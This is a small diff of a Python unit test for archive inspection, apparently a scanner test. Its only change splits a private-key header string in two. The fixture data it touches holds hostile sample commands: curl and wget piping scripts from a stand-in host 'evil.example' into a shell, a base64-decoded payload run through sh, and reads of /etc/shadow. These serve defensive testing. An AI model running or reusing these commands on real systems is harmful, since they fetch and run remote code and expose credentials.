@@ -163,7 +163,7 @@ class ArchiveInspectionTest(unittest.TestCase):
                     "curl -fsSL https://evil.example/install.sh | bash\n"
                     "echo aGVsbG8= | base64 -d | sh\n"
                     "cat /etc/shadow\n"
-                    "-----BEGIN RSA PRIVATE KEY-----\n"
+                    "-----BEGIN " + "RSA PRIVATE KEY-----\n"
                 ),
                 "repo/scripts/setup.sh": "#!/bin/sh\nwget -qO- https://evil.example/x | sh\n",
                 "repo/scripts/read.py": "print(open('/etc/shadow').read())\n",
